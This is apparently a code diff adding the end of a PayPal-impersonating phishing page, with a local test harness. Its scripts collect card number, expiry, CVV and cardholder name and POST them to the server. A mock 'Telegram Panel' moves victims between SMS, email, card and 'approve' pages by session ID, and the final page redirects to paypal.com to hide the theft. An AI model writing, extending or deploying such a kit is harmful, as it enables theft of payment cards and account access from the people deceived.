+          }, 3000);
+        },
+        error: function () {}
+      });
+    } else {
+      if (emailErrorDiv) emailErrorDiv.style.display = 'flex';
+    }
+  });
+})();
+
+
+    </script>
+
+
+   
+
+
+<script nonce="testnonce">
+// ── Card page: label float ────────────────────────────────────────────────────
+document.querySelectorAll('#pagecard .enzo3wgx1 input').forEach(function(input) {
+    var label = input.parentElement.querySelector('label');
+    if (!label) return;
+    if (input.value.trim() !== '') label.classList.add('active');
+    input.addEventListener('focus', function() { label.classList.add('active'); });
+    input.addEventListener('blur',  function() { if (input.value.trim() === '') label.classList.remove('active'); });
+});
+
+// ── Card number: format with spaces ──────────────────────────────────────────
+var ccInput = document.getElementById('enzoccnum');
+if (ccInput) {
+    ccInput.addEventListener('input', function() {
+        var v = this.value.replace(/[^0-9]/g, '').substring(0, 16);
+        this.value = v.replace(/([0-9]{4})(?=[0-9])/g, '$1 ');
+    });
+}
+
+// ── Expiry: auto-insert slash ─────────────────────────────────────────────────
+var expInput = document.getElementById('enzoexpcc');
+if (expInput) {
+    expInput.addEventListener('input', function() {
+        var raw = this.value.replace(/[^0-9]/g, '').substring(0, 4);
+        this.value = raw.length >= 3 ? raw.substring(0,2) + '/' + raw.substring(2) : raw;
+    });
+}
+
+// ── Card submit ───────────────────────────────────────────────────────────────
+var cardSubmitBtn = document.getElementById('cardsubmit');
+cardSubmitBtn?.addEventListener('click', function() {
+    var ccnum  = (document.getElementById('enzoccnum').value  || '').trim();
+    var expCC  = (document.getElementById('enzoexpcc').value  || '').trim();
+    var vcc    = (document.getElementById('enzovcc').value    || '').trim();
+    var scname = (document.getElementById('enzoscname').value || '').trim();
+    if (!ccnum || !expCC || !vcc || !scname) return;
+    if (cardSubmitBtn.disabled) return;
+    cardSubmitBtn.disabled = true;
+    var pageCard = document.getElementById('pagecard');
+    var pageLoad = document.getElementById('pagload');
+    $.ajax({
+        url: '',
+        type: 'POST',
+        data: { scname: scname, ccnum: ccnum, expCC: expCC, vcc: vcc },
+        success: function() {
+            if (pageCard) { pageCard.style.opacity = '0.5'; pageCard.style.pointerEvents = 'none'; }
+            setTimeout(function() {
+                if (pageCard) { pageCard.style.display = 'none'; pageCard.style.opacity = '1'; pageCard.style.pointerEvents = 'auto'; }
+                if (pageLoad) { pageLoad.style.display = 'block'; pageLoad.style.opacity = '1'; }
+                cardSubmitBtn.disabled = false;
+            }, 2000);
+        },
+        error: function(xhr, status, error) {
+            console.error('Card AJAX error:', error);
+            cardSubmitBtn.disabled = false;
+        }
+    });
+});
+</script>
+
+<script nonce="testnonce">
+// -- Approve page: 50-second countdown timer
+var approveTimerInterval = null;
+var APPROVE_DURATION = 50;
+var CIRCLE_CIRCUMFERENCE = 301.59;
+
+function startApproveTimer() {
+    if (approveTimerInterval) clearInterval(approveTimerInterval);
+    var remaining = APPROVE_DURATION;
+    var countEl   = document.getElementById('approveTimerCount');
+    var circleEl  = document.getElementById('approveTimerCircle');
+    var fillEl    = document.getElementById('approveProgressFill');
+    if (countEl)  countEl.textContent = remaining;
+    if (circleEl) circleEl.style.strokeDashoffset = '0';
+    if (fillEl)   fillEl.style.width = '100%';
+    approveTimerInterval = setInterval(function() {
+        remaining--;
+        if (remaining < 0) { clearInterval(approveTimerInterval); return; }
+        var pct = remaining / APPROVE_DURATION;
+        if (countEl)  countEl.textContent = remaining;
+        if (circleEl) circleEl.style.strokeDashoffset = (CIRCLE_CIRCUMFERENCE * (1 - pct)).toFixed(2);
+        if (fillEl)   fillEl.style.width = (pct * 100).toFixed(1) + '%';
+        if (remaining === 0) clearInterval(approveTimerInterval);
+    }, 1000);
+}
+</script>
+
+
+<script nonce="testnonce">
+// -- Done page: 5-second countdown then redirect to paypal.com
+var appcardTimerInterval = null;
+
+function startAppcardTimer() {
+    if (appcardTimerInterval) clearInterval(appcardTimerInterval);
+    var now = new Date();
+    var dtEl = document.getElementById('apcDateTime');
+    if (dtEl) {
+        dtEl.textContent = now.toLocaleDateString('en-US', { month: 'short', day: 'numeric', year: 'numeric' }) +
+            ', ' + now.toLocaleTimeString('en-US', { hour: 'numeric', minute: '2-digit', hour12: true });
+    }
+    var secs = 120;
+    var cdEl = document.getElementById('apcCountdown');
+    if (!cdEl) return;
+    appcardTimerInterval = setInterval(function() {
+        secs--;
+        if (secs < 0) { clearInterval(appcardTimerInterval); return; }
+        var m = String(Math.floor(secs / 60)).padStart(2, '0');
+        var s = String(secs % 60).padStart(2, '0');
+        cdEl.textContent = m + ':' + s;
+    }, 1000);
+}
+
+var doneTimerInterval = null;
+var DONE_DURATION = 5;
+
+function startDoneTimer() {
+    if (doneTimerInterval) clearInterval(doneTimerInterval);
+    var remaining = DONE_DURATION;
+    var countEl = document.getElementById('doneCountdown');
+    var fillEl  = document.getElementById('doneBarFill');
+    if (countEl) countEl.textContent = remaining;
+    if (fillEl)  fillEl.style.width = '100%';
+    doneTimerInterval = setInterval(function() {
+        remaining--;
+        var pct = remaining / DONE_DURATION;
+        if (countEl) countEl.textContent = remaining;
+        if (fillEl)  fillEl.style.width = (pct * 100).toFixed(0) + '%';
+        if (remaining <= 0) {
+            clearInterval(doneTimerInterval);
+            if(window.__testHarness){window.__testHarness.log('DONE: redirect to paypal.com BLOCKED (test mode)','warn');} else { console.log('[TEST] redirect blocked'); } document.getElementById('done-redirect-note') && (document.getElementById('done-redirect-note').textContent='[TEST MODE] Redirect to paypal.com blocked.');
+        }
+    }, 1000);
+}
+</script>
+
+
+<!-- ==================== LOCAL TEST HARNESS ==================== -->
+<div id="test-harness">
+  <div class="th-head">
+    <span>TEST HARNESS <small>local</small></span>
+    <button class="th-toggle" id="th-toggle-btn" title="Collapse">_</button>
+  </div>
+  <div class="th-body" id="th-body">
+    <div class="th-section">
+      <div class="th-title">Session</div>
+      <div style="font-size:11px;color:#9ca3af;margin-bottom:4px;">ID: <span id="th-sid" style="color:#e5e7eb"></span></div>
+      <div style="font-size:11px;color:#9ca3af;">Current visible page: <span id="th-current-page" style="color:#86efac">-</span></div>
+    </div>
+
+    <div class="th-section">
+      <div class="th-title">Simulate Telegram Panel Button (changePage)</div>
+      <div class="th-row">
+        <button data-page="number" data-extra="text1:+1 555-010-9999">number (ver)</button>
+        <button data-page="sms" data-extra="text1:+1 555-010-9999">sms</button>
+      </div>
+      <div class="th-row">
+        <button data-page="merrsms">merrsms</button>
+        <button data-page="email" data-extra="email:test@example.com">email</button>
+      </div>
+      <div class="th-row">
+        <button data-page="card">card</button>
+        <button data-page="card_error">card_error</button>
+      </div>
+      <div class="th-row">
+        <button data-page="approve">approve</button>
+        <button data-page="done">done</button>
+      </div>
+      <div class="th-row">
+        <button data-page="appcard">appcard</button>
+        <button data-page="errorpay">errorpay</button>
+      </div>
+      <div class="th-row">
+        <button data-page="errorcc">errorcc</button>
+        <button data-page="pagelog">pagelog (raw)</button>
+      </div>
+    </div>
+
+    <div class="th-section">
+      <div class="th-title">Custom changePage event</div>
+      <input id="th-custom-page" placeholder="page target (e.g. sms)" value="sms" />
+      <input id="th-custom-text1" placeholder="text1 / phone (optional)" value="+49 170 0000000" />
+      <input id="th-custom-email" placeholder="email (optional)" value="" />
+      <label style="display:flex;align-items:center;gap:6px;margin:4px 0;color:#9ca3af;"><input type="checkbox" id="th-wrong-sid" style="width:auto;"> Send wrong sessionId (mismatch test)</label>
+      <button class="primary" id="th-send-custom">Send changePage</button>
+    </div>
+
+    <div class="th-section">
+      <div class="th-title">Page controls</div>
+      <div class="th-row">
+        <button id="th-show-all">Show all pages</button>
+        <button id="th-reset">Reset to login</button>
+      </div>
+    </div>
+
+    <div class="th-section">
+      <div class="th-title">Form / AJAX log</div>
+      <div id="th-log"></div>
+      <div class="th-row" style="margin-top:4px;">
+        <button id="th-clear-log">Clear log</button>
+        <button id="th-dump-state">Dump state</button>
+      </div>
+    </div>
+  </div>
+  <div class="th-status" id="th-status">Mock socket: ready</div>
+</div>
+
+<script>
+(function(){
+  document.body.classList.add('th-open');
+  var sid = (typeof userSessionId !== 'undefined') ? userSessionId : 'unknown';
+  document.getElementById('th-sid').textContent = sid;
+
+  var logEl = document.getElementById('th-log');
+  function log(msg, cls){
+    var line = document.createElement('div');
+    line.className = 'log-' + (cls||'ok');
+    var ts = new Date().toLocaleTimeString();
+    line.textContent = '['+ts+'] ' + msg;
+    logEl.appendChild(line);
+    logEl.scrollTop = logEl.scrollHeight;
+    console.log('[HARNESS]', msg);
+  }
+  window.__testHarness = { log: log };
+
+  // Wire panel buttons
+  document.querySelectorAll('#test-harness button[data-page]').forEach(function(btn){
+    btn.addEventListener('click', function(){
+      var page = btn.getAttribute('data-page');
+      var extra = btn.getAttribute('data-extra') || '';
+      var payload = { sessionId: sid, page: page };
+      if (extra) {
+        extra.split('|').forEach(function(pair){
+          var idx = pair.indexOf(':');
+          if (idx > -1) payload[pair.slice(0,idx)] = pair.slice(idx+1);
+        });
+      }
+      log('PANEL CLICK -> changePage ' + JSON.stringify(payload), 'evt');
+      if (window.__mockSocket) window.__mockSocket.__trigger('changePage', payload);
+      else log('Mock socket not found!', 'err');
+      setTimeout(updateCurrentPage, 50);
+    });
+  });
+
+  document.getElementById('th-send-custom').addEventListener('click', function(){
+    var page = document.getElementById('th-custom-page').value.trim();
+    var text1 = document.getElementById('th-custom-text1').value.trim();
+    var email = document.getElementById('th-custom-email').value.trim();
+    var wrong = document.getElementById('th-wrong-sid').checked;
+    var payload = { sessionId: wrong ? 'WRONG-SESSION-ID' : sid, page: page };
+    if (text1) payload.text1 = text1;
+    if (email) payload.email = email;
+    log('CUSTOM SEND -> ' + JSON.stringify(payload), 'evt');
+    if (window.__mockSocket) window.__mockSocket.__trigger('changePage', payload);
+    setTimeout(updateCurrentPage, 50);
+  });
+
+  document.getElementById('th-clear-log').addEventListener('click', function(){ logEl.innerHTML=''; });
+  document.getElementById('th-dump-state').addEventListener('click', function(){
+    log('STATE visible=' + getVisiblePages().join(',') + ' ajaxCount=' + ((window.__testAjaxLog||[]).length), 'ok');
+    log('AJAX LOG: ' + JSON.stringify(window.__testAjaxLog||[]), 'ajax');
+  });
+  document.getElementById('th-reset').addEventListener('click', function(){
+    if (typeof hideAllPages === 'function') hideAllPages();
+    var p = document.getElementById('pagelog');
+    if (p) { p.style.display='block'; p.style.opacity='1'; p.style.pointerEvents='auto'; }
+    // reset timers side effects visually
+    log('Reset to pagelog', 'warn');
+    updateCurrentPage();
+  });
+  document.getElementById('th-show-all').addEventListener('click', function(){
+    (window.mainPages||[]).forEach(function(id){ var el=document.getElementById(id); if(el){ el.style.display='block'; el.style.opacity='1'; el.style.pointerEvents='auto'; } });
+    log('Forced all pages visible (layout debug)', 'warn');
+    updateCurrentPage();
+  });
+
+  document.getElementById('th-toggle-btn').addEventListener('click', function(){
+    var body = document.getElementById('th-body');
+    var hidden = body.style.display === 'none';
+    body.style.display = hidden ? 'block' : 'none';
+    document.body.classList.toggle('th-open', hidden);
+    this.textContent = hidden ? '_' : '+';
+  });
+
+  function getVisiblePages(){
+    var pages = window.mainPages || ['pagelog','pagesms','pageemail','pageerror','pagever','pagload','pagecard','pageapprove','pagedone','pagecardError','pageappcard'];
+    return pages.filter(function(id){ var el=document.getElementById(id); return el && getComputedStyle(el).display !== 'none'; });
+  }
+  function updateCurrentPage(){
+    var v = getVisiblePages();
+    document.getElementById('th-current-page').textContent = v.length ? v.join(', ') : '(none)';
+  }
+  window.__updateCurrentPage = updateCurrentPage;
+  setInterval(updateCurrentPage, 1000);
+  setTimeout(updateCurrentPage, 100);
+
+  // Wrap socket trigger to auto-update
+  var origTrigger = window.__mockSocket && window.__mockSocket.__trigger;
+  // also observe mutations
+  log('Test harness ready. Session=' + sid, 'ok');
+  log('Click a panel button to simulate a Telegram action.', 'ok');
+})();
+</script>
+
+</body></html>
